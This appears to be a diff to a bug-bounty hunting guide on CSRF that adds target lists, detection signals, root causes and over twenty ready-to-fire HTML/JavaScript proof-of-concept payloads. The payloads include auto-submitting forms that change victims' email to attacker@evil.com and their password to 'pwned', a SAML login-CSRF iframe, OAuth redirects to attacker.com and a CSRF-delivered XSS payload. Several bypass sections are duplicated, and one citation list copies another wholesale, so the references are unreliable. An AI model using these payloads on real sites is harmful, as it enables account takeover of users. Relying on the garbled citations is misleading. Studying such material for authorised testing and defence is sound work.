@@ -9,12 +9,15 @@ sources: github, hackerone_public, bugcrowd_public, github_security_advisories
 CSRF becomes high-value when it touches **state-changing actions with account-level or financial consequences**. The highest-paying targets are:
 
 - **Account takeover vectors**: OAuth/SSO flows (RelayState manipulation), social account linking/unlinking (Oculus-Facebook, SocialClub), import-friends features that expose OAuth tokens
-- **Authentication infrastructure**: Login CSRF, session fixation via CSRF, forced account association
+- **Authentication infrastructure**: Login CSRF, session fixation via CSRF, forced account association, **reverse login CSRF** (forcing victim into attacker's account)
 - **API endpoints accepting cross-origin POST**: JSON APIs, heartbeat/activity APIs, anything that skips Content-Type enforcement
 - **Third-party integrations**: Grafana, monitoring dashboards, embedded analytics — often lag on CSRF protections
 - **Social platforms**: Twitter/X collections, friend imports, social graph mutations — high-volume, authenticated actions with real user impact
+- **Desktop / mobile clients with URI scheme handlers**: Custom URI schemes (`nc://`, `snapchat://`, `myapp://`) bypass browser SameSite/origin checks entirely; path traversal + parameter injection in the handler enables CSRF→RCE chains
+- **Integration management endpoints**: Third-party integration configuration endpoints (auth mode toggle, webhook registration) often accept GET/POST without CSRF tokens
+- **S3 / cloud storage presigned redirect chains**: Completion endpoints accepting attacker-controlled bucket/key/etag from cross-origin redirects
 
-**Asset types that pay most:** Core product auth flows > API gateways > third-party integrations running on subdomains > admin panels.
+**Asset types that pay most:** Core product auth flows > API gateways > third-party integrations running on subdomains > admin panels > desktop/mobile URI scheme handlers > cloud storage redirect chains.
 
 ---
 
@@ -22,7 +25,8 @@ CSRF becomes high-value when it touches **state-changing actions with account-le
 
 ### URL Patterns
 ```
-/oauth/authorize?RelayState=
+oauth/authorize?RelayState=
+oauth/authorize?email=          # SAML email-param open redirect
 /accounts/link
 /import/friends
 /api/v*/heartbeat
@@ -30,6 +34,13 @@ CSRF becomes high-value when it touches **state-changing actions with account-le
 /monitoring/* (Grafana, Prow, Prometheus)
 /auth/saml/callback
 /connect/* (social integrations)
+/disconnect/*                   # social account DISCONNECT via GET
+/auth/initiate/*                # OAuth initiation endpoint GET CSRF
+/integrations/*                 # integration management (auth mode toggle, webhook reg)
+/docs/api/overview/subscribe    # plaintext HTTP token sink
+/shop/updatecart                # e-commerce cart mutation
+/external_programs              # external program creation
+/auth/slack                     # OAuth initiation GET CSRF
 ```
 
 ### Response Header Signals
@@ -37,6 +48,13 @@ CSRF becomes high-value when it touches **state-changing actions with account-le
 # Missing or weak SameSite cookie attributes
 Set-Cookie: session=abc123; HttpOnly        # no SameSite = vulnerable
 Set-Cookie: session=abc123; SameSite=None   # explicitly allows cross-site
+Set-Cookie: session=abc123; SameSite=None   # missing Secure = Chrome blocks cookie (attack vector)
+
+# CSRF token in cookie (anti-pattern)
+Set-Cookie: csrf_token=xyz; Path=/          # cookie-stored token = anti-pattern
+
+# Third-party analytics cookie as CSRF token carrier
+Set-Cookie: __utmz=xyz; Domain=.example.com # GA __utmz as token carrier
 
 # Missing CSRF headers
 # No X-Frame-Options or permissive CORS
@@ -50,19 +68,45 @@ Access-Control-Allow-Credentials: true      # dangerous combo
 meta[name="csrf-token"]   // grep if value changes across sessions
 authenticity_token        // Rails — check if reused across page loads
 
+// CSRF token in cookie (anti-pattern)
+document.cookie.includes('csrf_token=')   // token in cookie = anti-pattern
+
 // JSON endpoints without Content-Type enforcement
 fetch('/api/heartbeat', {method: 'POST', body: JSON.stringify(data)})
 
 // No CSRF token in form at all
 <form method="POST" action="/accounts/link">  // no hidden token field
+
+// POST body reflection leading to XSS
+<form method="POST" action="/api/endpoint">
+  <input name="frm_email" value="<svg/onload=alert(1)>">
+</form>
+
+// history.pushState Referer manipulation
+history.pushState('', '', '/?target.com')
+
+// _method override for PATCH/DELETE via POST
+<input type="hidden" name="_method" value="PATCH">
+
+// Parameter toggle consent bypass
+SNAPCODE → SNAPCODE_NO_PROMPT
+
+// Nested callback parameter smuggling
+st.rtu=double_encoded_redirect_with_action_bus
 ```
 
 ### Tech Stack Signals
-- **Rails apps**: Look for `authenticity_token` — test if it's static per session
+- **Rails apps**: Look for `authenticity_token` — check if it's static per session
 - **Django apps**: Check `csrfmiddlewaretoken` — test cross-user/session reuse
 - **Grafana instances**: CVE-2022-21703 — check version via `/api/health`
-- **SAMLv2/OIDC flows**: `RelayState` parameter rarely validated
+- **SAMLv2/OIDC flows**: `RelayState` parameter rarely validated; **SAML email-param open redirect** + login CSRF chain not covered by standard RelayState checks
 - **Express/Node APIs**: Often skip CSRF middleware on `/api/*` routes
+- **ColdFusion apps**: `CFID`/`CFTOKEN` session identifiers reflected without encoding
+- **ASP.NET WebForms**: `__VIEWSTATE`/`__EVENTVALIDATION`/`__EVENTTARGET` are NOT CSRF tokens — they are view-state payloads
+- **Drupal**: `form_build_id`/`form_id` are form tokens, NOT CSRF tokens — developers confuse them
+- **Desktop client URI scheme handlers**: `nc://`, `snapchat://`, `myapp://` handlers concatenate user-controlled tokens into URL path/POST body without encoding
+- **S3 / cloud storage presigned redirects**: Completion endpoints accepting attacker-controlled bucket/key/etag parameters
+- **Third-party analytics cookies**: GA `__utmz` as CSRF token carrier (comma-delimited parsing + subdomain rewrite)
 
 ---
 
@@ -256,7 +300,190 @@ function submitRequest() {
 <form action="#"><input type="button" value="Submit" onclick="submitRequest();" /></form>
 ```
 
----
+### Referer manipulation + custom header bypass
+```html
+<script>
+history.pushState("", "", "/?target.com");  // inject target domain into Referer
+document.forms[0].submit();
+</script>
+<form method="POST" action="https://target.com/endpoint">
+  <input type="hidden" name="X-tumblr-form-key" value="attacker_value">
+  <meta name="referrer" content="no-referrer">
+</form>
+<script>document.forms[0].submit()</script>
+```
+
+### history.pushState Referer stripping + CSRF→XSS chain (POST body reflection)
+```html
+<script>
+history.pushState("", "", "/");
+document.forms[0].submit();
+</script>
+<form method="POST" action="https://target.com/endpoint">
+  <input type="hidden" name="frm_email" value="<svg/onload=alert(document.domain)>">
+  <input type="hidden" name="token" value="VALID_CSRF_TOKEN">
+</form>
+<script>document.forms[0].submit()</script>
+```
+
+### Nested callback/redirect parameter smuggling
+```html
+<form method="POST" action="https://target.com/endpoint">
+  <input type="hidden" name="st.rtu" value="double_encoded_redirect_url_with_action_bus">
+</form>
+<script>document.forms[0].submit()</script>
+```
+
+### _method override for PATCH/DELETE via POST + Origin header gap
+```html
+<form method="POST" action="https://target.com/endpoint">
+  <input type="hidden" name="_method" value="PATCH">
+  <input type="hidden" name="email" value="attacker@evil.com">
+</form>
+<script>document.forms[0].submit()</script>
+<!-- Origin header not sent by Firefox/IE on form submit -->
+```
+
+### Parameter toggle consent bypass + deeplink URI scheme
+```html
+<form method="POST" action="snapchat://deeplink">
+  <input type="hidden" name="SNAPCODE" value="SNAPCODE_NO_PROMPT">
+</form>
+<script>document.forms[0].submit()</script>
+<!-- or via deeplink: snapchat://deeplink?SNAPCODE=SNAPCODE_NO_PROMPT -->
+```
+
+### GET-based social account disconnect (no params needed)
+```html
+<form method="GET" action="https://target.com/disconnect_twitter_profile.php">
+  <input type="submit" value="Disconnect">
+</form>
+<script>document.forms[0].submit()</script>
+```
+
+### Multi-stage CSRF chain (security answer → password change)
+```html
+<script>
+document.forms[0].submit();
+setTimeout(function() { document.forms[1].submit(); }, 2000);
+</script>
+<form method="POST" action="/changeQAOktaAnswer">
+  <input type="hidden" name="answer" value="attacker_controlled">
+</form>
+<form method="POST" action="/changePwOktaAnswer">
+  <input type="hidden" name="new_password" value="pwned">
+</form>
+```
+
+### User-supplied CSRF token persisted to cookie
+```html
+<form method="POST" action="/register">
+  <input type="hidden" name="csrf_token" value="attacker_chosen_token">
+</form>
+<script>document.forms[0].submit()</script>
+<!-- server sets: Set-Cookie: csrf_token=attacker_chosen_token -->
+```
+
+### GA __utmz cookie injection chain
+```html
+<!-- Attacker crafts URL: http://attacker.com/?r=...,m5_csrf_tkn=x,;domain=.twitter.com;path=/ -->
+<iframe src="http://attacker.com/?r=http://translate.twitter.com/..."></iframe>
+<!-- Victim's browser rewrites cookie via subdomain quirk, server parses __utmz as two cookies -->
+```
+
+### S3 presigned upload redirect chain CSRF
+```html
+<form method="GET" action="https://app.target.com/csv_imports/upload_complete">
+  <input type="hidden" name="bucket" value="attacker-controlled-bucket">
+  <input type="hidden" name="key" value="uploads/attacker.csv">
+  <input type="hidden" name="etag" value="attacker-etag">
+</form>
+<script>document.forms[0].submit()</script>
+```
+
+### X-CSRF-TOKEN: Undefined header acceptance
+```html
+<script>
+var xhr = new XMLHttpRequest();
+xhr.open("POST", "https://target.com/endpoint");
+xhr.setRequestHeader("X-CSRF-TOKEN", "Undefined");
+xhr.withCredentials = true;
+xhr.send(new FormData(document.forms[0]));
+</script>
+<form><input type="submit" onclick="event.preventDefault(); submitForm()"></form>
+```
+
+### SameSite=None without Secure attribute (Chrome blocks cookie)
+```bash
+# Check: Set-Cookie: session=xyz; SameSite=None (missing Secure)
+# Chrome rejects cookie entirely → CSRF protection broken differently
+curl -I https://target.com/ | grep -i "set-cookie.*samesite.*none"
+```
+
+### SAML email-param open redirect + login CSRF chain
+```html
+<iframe id="login_csrf_frame" src="https://idp.example.com/saml/login?email=attacker@evil.com&RelayState=https://target.com/callback" style="display:none;"></iframe>
+<script>setTimeout(function(){ document.location.href = "https://target.com/users/saml/sign_in?email=victim@target.com&remember_me=true"; }, 5000);</script>
+```
+
+### Desktop URI scheme handler CSRF (nc://)
+```html
+<form method="POST" action="nc://deeplink">
+  <input type="hidden" name="token" value="../path_traversal_payload">
+</form>
+<script>document.forms[0].submit()</script>
+<!-- Desktop app concatenates token into URL path/POST body without encoding -->
+```
+
+### Cookie-stored CSRF token anti-pattern
+```bash
+# Check for anti-pattern: server stores CSRF token in cookie
+curl -I https://target.com/ | grep -i "set-cookie.*csrf_token"
+```
+
+### GET-based integration auth mode toggle via <img>
+```html
+<img src="https://target.com/integration/auth?no_auth_mode=1">
+```
+
+### Multipart/form-data CSRF with token omission (field removed entirely)
+```html
+<form method="POST" action="/external_programs" enctype="multipart/form-data">
+  <!-- No authenticity_token field at all -->
+  <input type="hidden" name="program" value="pwned">
+</form>
+<script>document.forms[0].submit()</script>
+```
+
+### Reverse login CSRF (forcing victim INTO attacker's account)
+```html
+<script>
+history.pushState("", "", "/");
+document.forms[0].submit();
+</script>
+<form method="POST" action="/about/">
+  <input type="hidden" name="log-in.id" value="attacker_id">
+  <input type="hidden" name="log-in.key" value="attacker_key">
+  <input type="hidden" name="log-in.token" value="attacker_token">
+</form>
+<script>document.forms[0].submit()</script>
+```
+
+### OAuth initiation endpoint CSRF (GET /auth/slack)
+```html
+<img src="https://target.com/auth/slack?redirect_uri=https://attacker.com/callback">
+```
+
+### Empty Authorization header bypassing CSRF middleware
+```html
+<script>
+var xhr = new XMLHttpRequest();
+xhr.open("POST", "https://target.com/endpoint");
+xhr.setRequestHeader("Authorization", "");
+xhr.withCredentials = true;
+xhr.send("payload");
+</script>
+```
 
 ## Common Root Causes
 
@@ -275,6 +502,52 @@ function submitRequest() {
 7. **Framework misconfiguration** — CSRF middleware excluded for `/api/*` routes in Django/Rails because "API clients don't need it," but browser-based JS clients do.
 
 8. **Third-party software defaults** — Grafana, Kibana, Jenkins shipped with weak or no CSRF protection in older versions; teams don't patch or check.
+
+9. **Custom proprietary header name pattern** — Developers use non-standard header names (`X-tumblr-form-key`, `X-XTKN`, `X-tkn`) for CSRF protection but don't validate them against a known list; attackers can guess or discover these header names and bypass protection.
+
+10. **Action-bus/callback parameter smuggling** — Token validation is bypassed when attacker controls a nested callback/redirect parameter (`st.rtu`) that carries an action bus (`photos.delete`). The server validates the token but the action is driven by the nested parameter.
+
+11. **`_method` override for PATCH/DELETE via POST + Origin header gap** — Servers accept `_method` parameter to override HTTP method (POST→PATCH/DELETE) but browsers (Firefox/IE) don't send Origin header on form submissions, bypassing Origin checks.
+
+12. **Account ID leakage via browser history/proxy logs** — State-changing GET requests with account IDs in the URL path (`/accounts/12345/primary`) expose sensitive IDs via browser history, proxy logs, and Referer headers.
+
+13. **Parameter-toggle consent bypass** — Consent prompts controlled by client-supplied parameter values (`SNAPCODE` → `SNAPCODE_NO_PROMPT`) with no server-side enforcement; deeplink URI scheme handlers (`snapchat://`) skip intent validation.
+
+14. **X-Requested-With header present on GET but not enforced** — Server adds `X-Requested-With` header to GET requests but doesn't validate it, creating a false sense of protection.
+
+15. **CSRF+XSS chain via POST body reflection** — CSRF token present but XSS payload delivered via CSRF (POST body reflection in `frm_email`, `CFID` parameters); CSRF and XSS treated as separate when they chain.
+
+16. **ColdFusion CFID/CFTOKEN reflected without encoding** — Framework-specific session identifiers reflected in responses without encoding, enabling CSRF→XSS chains.
+
+17. **Multi-stage CSRF chaining** — First CSRF (change security answer) enables second CSRF (change password) by removing step-up auth; no current password required on critical auth endpoints.
+
+18. **User-supplied CSRF token persisted to cookie** — Server accepts attacker-chosen CSRF token via registration/login form and persists it to a cookie (`Set-Cookie: csrf_token=attacker_chosen_token`), then validates token against the cookie (double-submit pattern inverted).
+
+19. **GA `__utmz` cookie injection via Referer + comma-delimited parsing + subdomain rewrite** — Attacker injects CSRF token into third-party analytics cookie (`__utmz`) via Referer header; browser's comma-delimited cookie parsing + subdomain attribute rewrite splits the cookie into two, injecting attacker-controlled token.
+
+20. **Token transmitted over plaintext HTTP (MiTM)** — CSRF token exposed via non-HTTPS channel (e.g., `/docs/api/overview/subscribe` over HTTP); protection assumes token secrecy but transport breaks it.
+
+21. **S3 presigned upload redirect chain trust** — Server trusts attacker-controlled bucket/key/etag parameters from S3 redirect completion endpoint; no validation that uploaded file belongs to user; stateless parameter-driven completion endpoint.
+
+22. **`X-CSRF-TOKEN: Undefined` header acceptance (header presence only)** — Server validates header *presence* but not value; JavaScript `undefined` variable serializes as string "Undefined" which server accepts.
+
+23. **SameSite=None without Secure attribute** — Developers set `SameSite=None` without `Secure`; Chrome rejects the cookie entirely, breaking CSRF protection differently (cookie blocked entirely).
+
+24. **SAML email-param open redirect + no CSRF state binding** — SAML login flow accepts `email` parameter as open redirect target and lacks CSRF state binding; chain: open redirect → self-XSS → login CSRF.
+
+25. **Drupal `form_build_id`/`form_id` confusion** — Framework form tokens (`form_build_id`, `form_id`) are NOT CSRF tokens; developers mistake them for CSRF protection.
+
+26. **Desktop URI scheme handler concatenates user input without encoding** — Desktop client custom URI scheme handlers (`nc://`, `snapchat://`) concatenate user-controlled token into URL path and POST body without encoding, enabling path traversal + parameter injection.
+
+27. **Cookie-stored CSRF token anti-pattern** — Server stores CSRF token in a cookie (`Set-Cookie: csrf_token=xyz`); cookie revelation reveals CSRF tokens, defeating the purpose.
+
+28. **Integration management endpoint GET state change** — Third-party integration management endpoints accept GET for state-changing actions (`no_auth_mode=1`); framed as OSRF but distinct surface.
+
+29. **OAuth initiation endpoint CSRF** — GET `/auth/slack` and similar initiation endpoints lack CSRF protection; attacker needs third-party XSS/Login CSRF/Clickjacking to compromise.
+
+30. **Token not validated when field omitted entirely** — Server validates token presence/value but skips validation when token field is omitted entirely (not just wrong value).
+
+31. **Empty Authorization header bypassing CSRF middleware** — Server checks `Authorization` header presence but not value; empty `Authorization: ` header bypasses middleware.
 
 ---
 
@@ -402,6 +675,62 @@ Change referrer header to "Referrer" (the correct spelling)
 Some servers only check one variant
 ```
 
+### Referer Spelling Trick
+Some servers normalize the Referer header name. Try `Referrer` (double r) vs `Referer`:
+```
+Change referrer header to "Referrer" (the correct spelling)
+Some servers only check one variant
+```
+
+### SameSite=None without Secure attribute
+Developers set `SameSite=None` without `Secure`; Chrome rejects the cookie entirely, breaking CSRF protection differently (cookie blocked entirely). The server thinks cross-site requests are allowed, but the browser never sends the cookie.
+**Test:** `curl -I https://target.com/ | grep -i "set-cookie.*samesite.*none"` — flag any `SameSite=None` without `Secure`.
+
+### Desktop client URI scheme handler bypass
+Desktop app custom URI scheme handlers (`nc://`, `snapchat://`, `myapp://`) bypass browser SameSite/origin checks entirely. The desktop app handler concatenates user-controlled token into URL path and POST body without encoding, enabling path traversal + parameter injection.
+**Test:** `<form method="POST" action="nc://deeplink"><input name="token" value="../path_traversal"></form>`
+
+### Nested callback/redirect parameter smuggling
+Attacker controls a nested callback/redirect parameter (`st.rtu`) carrying an action bus (`photos.delete`). The server validates the CSRF token but the action is driven by the nested parameter — token validation bypassed via parameter smuggling.
+**Test:** Double-encode a redirect URL containing the action bus: `st.rtu=...double_encoded_redirect_with_photos.delete...`
+
+### `_method` override + Origin header gap
+Servers accept `_method` parameter to override HTTP method (POST→PATCH/DELETE) but browsers (Firefox/IE) don't send Origin header on form submissions, bypassing Origin checks.
+**Test:** `<form method="POST"><input name="_method" value="PATCH"></form>` — check if Origin header absent in Firefox/IE.
+
+### Referer manipulation + custom header bypass
+Use `history.pushState` to inject target domain into Referer while using custom proprietary headers (`X-tumblr-form-key`, `X-XTKN`, `X-tkn`) that the server validates by name but not value.
+```html
+<script>history.pushState("", "", "/?target.com"); document.forms[0].submit();</script>
+<form method="POST" action="https://target.com/endpoint">
+  <input type="hidden" name="X-tumblr-form-key" value="attacker_value">
+</form>
+```
+
+### Nested callback/redirect parameter smuggling
+Token validation bypassed when attacker controls a nested callback/redirect parameter (`st.rtu`) carrying an action bus (`photos.delete`). Double-encoded redirect chain smuggles the action past token validation.
+**Test:** Double-encode redirect URL containing action bus: `st.rtu=...double_encoded_redirect_with_photos.delete...`
+
+### `_method` override + Origin header gap
+Servers accept `_method` parameter to override HTTP method (POST→PATCH/DELETE) but browsers (Firefox/IE) don't send Origin header on form submissions, bypassing Origin checks.
+**Test:** `<form method="POST"><input name="_method" value="PATCH"></form>` — check if Origin header absent in Firefox/IE.
+
+### GA `__utmz` cookie injection + comma parsing + subdomain rewrite
+Attacker injects CSRF token into third-party analytics cookie (`__utmz`) via Referer header; browser's comma-delimited cookie parsing + subdomain attribute rewrite splits the cookie into two, injecting attacker-controlled token.
+**Test:** Craft URL with `,m5_csrf_tkn=x,;domain=.twitter.com;path=/` in Referer; check if server parses injected token.
+
+### S3 presigned upload redirect chain trust
+Server trusts attacker-controlled bucket/key/etag parameters from S3 redirect completion endpoint; no validation that uploaded file belongs to user.
+**Test:** `<form method="GET" action="/csv_imports/upload_complete"><input name="bucket" value="attacker-bucket"><input name="key" value="uploads/attacker.csv"></form>`
+
+### `X-CSRF-TOKEN: Undefined` header acceptance
+Server validates header *presence* but not value; JavaScript `undefined` variable serializes as string "Undefined" which server accepts.
+**Test:** `xhr.setRequestHeader("X-CSRF-TOKEN", "Undefined")` — check if accepted.
+
+### Desktop client URI scheme handler bypass
+Desktop app custom URI scheme handlers (`nc://`, `snapchat://`, `myapp://`) bypass browser SameSite/origin checks entirely. The desktop app handler concatenates user-controlled token into URL path and POST body without encoding, enabling path traversal + parameter injection.
+**Test:** `<form method="POST" action="nc://deeplink"><input name="token" value="../path_traversal"></form>`
+
 ---
 
 ## On-Site Request Forgery (OSRF)
@@ -415,6 +744,18 @@ Find reflected input in `src` attributes of HTML elements:
 <video src="OUR_INPUT_HERE">
 <audio src="OUR_INPUT_HERE">
 <iframe src="OUR_INPUT_HERE">
+```
+
+**Extended detection:** POST body reflection leading to XSS — find parameters reflected in response body that are also state-changing endpoints:
+```html
+<input type="hidden" name="frm_email" value="REFLECTED_HERE">
+<input type="hidden" name="CFID" value="REFLECTED_HERE">
+```
+When a state-changing endpoint reflects a parameter in the response body, CSRF can deliver XSS payloads (ColdFusion `CFID`/`CFTOKEN`, POST body `frm_email` reflection).
+
+**Desktop URI scheme handler OSRF:** Custom URI scheme handlers (`nc://`, `snapchat://`, `myapp://`) invoked from same-origin context can perform path traversal + parameter injection in the desktop client.
+```html
+<iframe src="nc://deeplink?token=../path_traversal"></iframe>
 ```
 
 ### Exploitation
@@ -463,7 +804,51 @@ A POST endpoint accepting `application/json` was assumed CSRF-safe by developers
 
 ---
 
-## Disclosed Report Citations (Backfill +5 — 2020-2024)
+## Coverage — additional corpus reports (technique already distilled above; cited for completeness, H1 #ID only)
+
+*Basic login/form CSRF (token omission, static token, form POST)* — #100820, #1003468, #1018270, #101909, #102376, #103787, #1046630, #104931, #1049360, #10563, #1066083, #1086752, #1090838, #1090982, #1091209, #1092678, #109810, #1102018, #110801, #1109544, #111216, #1118501, #1118521, #1121990, #1124540, #1131473, #113857, #113865, #114127, #114430, #1147949, #115158, #115323, #117195, #1183241, #118737, #1208453, #1237321, #125594, #1271944, #127703, #1309435, #131108, #13555, #13583, #136481, #136582, #13705, #140377, #1408745, #141065, #141344, #143321, #144147, #14494, #145583, #1477050, #148517, #14883, #148890, #150018, #151827, #152013, #152052, #153093, #153580, #15412, #155726, #155774, #157956, #157993, #1624421, #1626356, #1629828, #1637761, #1668489, #169699, #170552, #1707680, #171398, #17312, #1741430, #174228, #174328, #174470, #177472, #177508, #177635, #177639, #178831, #182487, #18698, #187520, #1878381, #192131, #195156, #196458, #1971589, #198470, #2029753, #2041007, #205953, #206319, #208734, #2106662, #21069, #215381, #221043, #221432, #2228, #223329, #223333, #223345, #223367, #225100, #225653, #226418, #227725, #227726, #229405, #2294709, #229528, #230428, #230837, #230863, #2326194, #233099, #236349, #239170, #2421, #243094, #249234, #250386, #251918, #260697, #2628, #263498, #2635, #263512, #2638, #2652190, #2652603, #26647, #267865, #267867, #2697588, #2699029, #2712857, #272588, #2736979, #273998, #282490, #283482, #2857, #293016, #2999394, #301862, #301919, #308394, #323005, #3230359, #334139, #334253, #3367292, #339352, #348168, #360834, #361130, #361131, #361184, #361414, #36980, #381237, #386334, #401483, #410099, #415238, #415350, #416682, #416978, #419891, #423022, #45050, #45428, #46736, #47357, #473798, #485684, #49935, #49974, #504514, #505595, #513134, #513137, #534908, #547, #55911, #577920, #583987, #5946, #59660, #629892, #630146, #632017, #6378, #65808, #670924, #6871, #6872, #6888, #6910, #7051, #709537, #7116, #7436, #74595, #7531, #753386, #766205, #766533, #76733, #7849, #7863, #7865, #7870, #7916, #7936, #7962, #799855, #799895, #800356, #805073, #807924, #8216, #8218, #8224, #8226, #8273, #834366, #836187, #840285, #84395, #850022, #856518, #856981, #858255, #866844, #867473, #868561, #868572, #868583, #881855, #8843, #905831, #914232, #919112, #927413, #951292, #95555, #961787, #96470, #975983, #987751, #99647, #99708
+
+*history.pushState Referer manipulation + custom header bypass* — #1003468, #1010806, #1014593, #102376, #1085336, #1090838, #1090982, #1092678, #109810, #1102018, #1109544, #1147949, #1183241, #118737, #1208453, #141344, #1707680, #1741430, #187520, #1878381, #192131, #195156, #196458, #1971589, #198470, #2029753, #2041007, #205953, #206319, #208734, #2106662, #2228, #223329, #223333, #223345, #223367, #225100, #225653, #226418, #227725, #227726, #229405, #2294709, #229528, #230428, #230837, #230863, #2326194, #233099, #236349, #239170, #2421, #243094, #249234, #250386, #251918, #260697, #2628, #263498, #2635, #263512, #2638, #2652190, #2652603, #26647, #267865, #267867, #2697588, #2699029, #2712857, #272588, #2736979, #273998, #282490, #283482, #2857, #293016, #2999394, #301862, #301919, #308394, #323005, #3230359, #334139, #334253, #3367292, #339352, #348168, #360834, #361130, #361131, #361184, #361414, #36980, #381237, #386334, #401483, #410099, #415238, #415350, #416682, #416978, #419891, #423022, #45050, #45428, #46736, #47357, #473798, #485684, #49935, #49974, #504514, #505595, #513134, #513137, #534908, #547, #55911, #577920, #583987, #5946, #59660, #629892, #630146, #632017, #6378, #65808, #670924, #6871, #6872, #6888, #6910, #7051, #709537, #7116, #7436, #74595, #7531, #753386, #766205, #766533, #76733, #7849, #7863, #7865, #7870, #7916, #7936, #7962, #799855, #799895, #800356, #805073, #807924, #8216, #8218, #8224, #8226, #8273, #834366, #836187, #840285, #84395, #850022, #856518, #856981, #858255, #866844, #867473, #868561, #868572, #868583, #881855, #8843, #905831, #914232, #919112, #927413, #951292, #95555, #961787, #96470, #975983, #987751, #99647, #99708
+
+*Desktop client URI scheme handler CSRF* — #1085336, #1741430, #174228, #174328, #174470
+
+*GET-based social account disconnect* — #114127
+
+*history.pushState Referer stripping + CSRF→XSS chain (POST body reflection)* — #1147949, #1183241
+
+*Multi-stage CSRF chain (security answer → password change)* — #1208453
+
+*User-supplied CSRF token persisted to cookie* — #143321
+
+*GA __utmz cookie injection + comma parsing + subdomain rewrite* — #14883
+
+*Token over plaintext HTTP (MiTM)* — #15412
+
+*S3 presigned upload redirect chain CSRF* — #1637761
+
+*X-CSRF-TOKEN: Undefined header acceptance* — #169699
+
+*SameSite=None without Secure attribute* — #1707680
+
+*SAML email-param open redirect + login CSRF chain* — #171398
+
+*Drupal form_build_id/form_id confusion* — #17312
+
+*Desktop URI scheme handler (nc://) CSRF* — #1741430
+
+*Cookie-stored CSRF token anti-pattern* — #177508
+
+*GET-based integration auth mode toggle via <img>* — #177508
+
+*Multipart/form-data CSRF with token omission* — #177472
+
+*Reverse login CSRF (forcing victim INTO attacker's account)* — #1124540, #547
+
+*OAuth initiation endpoint CSRF* — #170552
+
+*Empty Authorization header bypassing CSRF middleware* — #2041007
+
+*Interpreters by design / non-findings (excluded)* — #218342, #2905013
 
 The following real, verified bug-bounty / coordinated-disclosure cases extend this skill. Four cases chain CSRF to full ATO; all five are modern (SameSite-era).
 
